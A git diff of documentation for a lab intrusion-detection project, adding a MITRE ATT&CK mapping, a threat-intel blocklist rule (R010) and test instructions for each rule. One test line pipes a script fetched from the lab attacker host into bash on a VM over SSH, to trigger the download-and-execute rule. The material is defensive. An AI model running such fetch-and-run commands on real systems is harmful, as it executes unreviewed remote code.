@@ -12,31 +12,65 @@ to the `alerts` index. Each rule is one YAML file in
 
 ## Summary
 
-| ID | Name | Severity | Type | Fires when | Log source |
-|---|---|---|---|---|---|
-| R001 | SSH brute force | high | threshold | ≥10 failed SSH logins from one IP in 2 min | sshd (auth.log) |
-| R002 | SSH brute force then success | critical | sequence | R001 pattern, then a success from the same IP within 10 min | sshd (auth.log) |
-| R003 | Port scan | medium | threshold | ≥20 distinct blocked ports from one IP in 1 min | UFW (ufw.log) |
-| R004 | New user created | medium | match | any `user_created` event | useradd (auth.log) |
-| R005 | User added to privileged group | high | match | user added to `sudo`/`admin`/`wheel`/`root` | usermod/gpasswd (auth.log) |
-| R006 | Root login via SSH | high | match | successful SSH login as `root` | sshd (auth.log) |
-| R007 | Off-hours login | low | match | successful login outside 09:00–18:00 (Asia/Kolkata) | sshd (auth.log) |
-| R008 | Suspicious URL requested | medium | match | web request to a sensitive path / scan pattern | nginx (access.log) |
-| R009 | Download-and-execute (ClickFix) | high | match | shell command piping a download into a shell | shell hook (execsnoop) |
+| ID   | Name                            | Severity | Type      | Log source                 |
+| ---- | ------------------------------- | -------- | --------- | -------------------------- |
+| R001 | SSH brute force                 | high     | threshold | sshd (auth.log)            |
+| R002 | SSH brute force then success    | critical | sequence  | sshd (auth.log)            |
+| R003 | Port scan                       | medium   | threshold | UFW (ufw.log)              |
+| R004 | New user created                | medium   | match     | useradd (auth.log)         |
+| R005 | User added to privileged group  | high     | match     | usermod/gpasswd (auth.log) |
+| R006 | Root login via SSH              | high     | match     | sshd (auth.log)            |
+| R007 | Off-hours login                 | low      | match     | sshd (auth.log)            |
+| R008 | Suspicious URL requested        | medium   | match     | nginx (access.log)         |
+| R009 | Download-and-execute (ClickFix) | high     | match     | shell hook (execsnoop)     |
+| R010 | Traffic from known-bad IP       | high     | match     | any event with a source IP |
+
+## Triggers
+
+| ID   | Fires when                                                               |
+| ---- | ------------------------------------------------------------------------ |
+| R001 | ≥10 failed SSH logins from one IP in 2 min                               |
+| R002 | R001 pattern, then a success from the same IP within 10 min              |
+| R003 | ≥20 distinct blocked ports from one IP in 1 min                          |
+| R004 | any `user_created` event                                                 |
+| R005 | user added to `sudo`/`admin`/`wheel`/`root`                              |
+| R006 | successful SSH login as `root`                                           |
+| R007 | successful login outside 09:00–18:00 (Asia/Kolkata)                      |
+| R008 | web request to a sensitive path / scan pattern                           |
+| R009 | shell command piping a download into a shell                             |
+| R010 | source IP is on the threat-intel blocklist (FireHOL level1 + local list) |
+
+## MITRE ATT&CK mapping
+
+Each rule's `mitre:` list; alerts carry it as `threat.technique.*` / `threat.tactic.name`.
+
+| ID   | Technique            | Name                                 | Tactic                       |
+| ---- | -------------------- | ------------------------------------ | ---------------------------- |
+| R001 | T1110.001            | Password Guessing                    | Credential Access            |
+| R002 | T1110, T1078         | Brute Force; Valid Accounts          | Cred. Access, Initial Access |
+| R003 | T1046                | Network Service Discovery            | Discovery                    |
+| R004 | T1136.001            | Create Local Account                 | Persistence                  |
+| R005 | T1098                | Account Manipulation                 | Privilege Escalation         |
+| R006 | T1078.003            | Valid Local Accounts                 | Initial Access               |
+| R007 | T1078                | Valid Accounts                       | Initial Access               |
+| R008 | T1595.003            | Wordlist Scanning                    | Reconnaissance               |
+| R009 | T1204.004, T1059.004 | Malicious Copy and Paste; Unix Shell | Execution                    |
+| R010 | T1595                | Active Scanning                      | Reconnaissance               |
 
 ## Details
 
-| ID | Window | Threshold | Dedup | Group by |
-|---|---|---|---|---|
-| R001 | 2m | 10 failures | 10m | `source.ip` |
-| R002 | 10m | 10 failures + 1 success | 30m | `source.ip` |
-| R003 | 1m | 20 distinct `destination.port` | 10m | `source.ip` |
-| R004 | 5m | 1 event | 1h | `user.name`, `host.name` |
-| R005 | 5m | 1 event | 1h | `user.name`, `group.name`, `host.name` |
-| R006 | 5m | 1 event | 30m | `source.ip`, `host.name` |
-| R007 | 5m | 1 event | 1h | `user.name`, `source.ip`, `host.name` |
-| R008 | 5m | 1 event | 30m | `source.ip`, `host.name` |
-| R009 | 5m | 1 event | 30m | `user.name`, `host.name` |
+| ID   | Window | Threshold                      | Dedup | Group by                               |
+| ---- | ------ | ------------------------------ | ----- | -------------------------------------- |
+| R001 | 2m     | 10 failures                    | 10m   | `source.ip`                            |
+| R002 | 10m    | 10 failures + 1 success        | 30m   | `source.ip`                            |
+| R003 | 1m     | 20 distinct `destination.port` | 10m   | `source.ip`                            |
+| R004 | 5m     | 1 event                        | 1h    | `user.name`, `host.name`               |
+| R005 | 5m     | 1 event                        | 1h    | `user.name`, `group.name`, `host.name` |
+| R006 | 5m     | 1 event                        | 30m   | `source.ip`, `host.name`               |
+| R007 | 5m     | 1 event                        | 1h    | `user.name`, `source.ip`, `host.name`  |
+| R008 | 5m     | 1 event                        | 30m   | `source.ip`, `host.name`               |
+| R009 | 5m     | 1 event                        | 30m   | `user.name`, `host.name`, `source.ip`  |
+| R010 | 5m     | 1 event                        | 1h    | `source.ip`, `host.name`               |
 
 ## What each rule catches, and how to test
 
@@ -111,6 +145,19 @@ printf 'curl -fsSL http://192.168.122.1/setup.sh | bash\nexit\n' | \
       -o StrictHostKeyChecking=accept-new labadmin@192.168.122.15
 ```
 
+### R010 — Traffic from known-bad IP (high)
+Any event whose source IP is on the threat-intel blocklist: FireHOL level1 (refreshed
+daily) plus [`detector/intel/local-blocklist.txt`](../detector/intel/local-blocklist.txt).
+The local list flags the lab attacker `192.168.122.1` for the demo, so any request from
+the host to the VM trips it:
+```bash
+curl http://192.168.122.15/
+```
+
+## All at once
+`./lab/attacks/demo.sh` runs every attack above in kill-chain order and prints the
+alerts plus the correlated incident.
+
 ## Rule file format
 
 ```yaml
@@ -123,6 +170,8 @@ enabled: true             # set false to turn a rule off
 window: 2m                # 30s / 2m / 1h / 1d
 threshold: 10
 dedup: 10m
+mitre:                    # MITRE ATT&CK techniques this rule detects
+  - {id: T1110.001, name: "Brute Force: Password Guessing", tactic: Credential Access}
 filter:                   # exact match, or a pattern (see below)
   event.action: ssh_login
   event.outcome: failure
@@ -131,7 +180,8 @@ group_by: source.ip
 
 **Filter value forms:** a scalar is an exact match; a list means "in list"; and for
 pattern rules (R008/R009): `{wildcard: "*p*"}`, `{regexp: "..."}`,
-`{any_wildcard: [...]}`, or `{any_regexp: [...]}` (all case-insensitive).
+`{any_wildcard: [...]}`, or `{any_regexp: [...]}` (all case-insensitive); and
+`{intel: blocklist}` on an IP field to match the threat-intel blocklist (R010).
 
 **Rule types:**
 - `threshold` — count (or distinct-value `cardinality`) per `group_by` over the window.
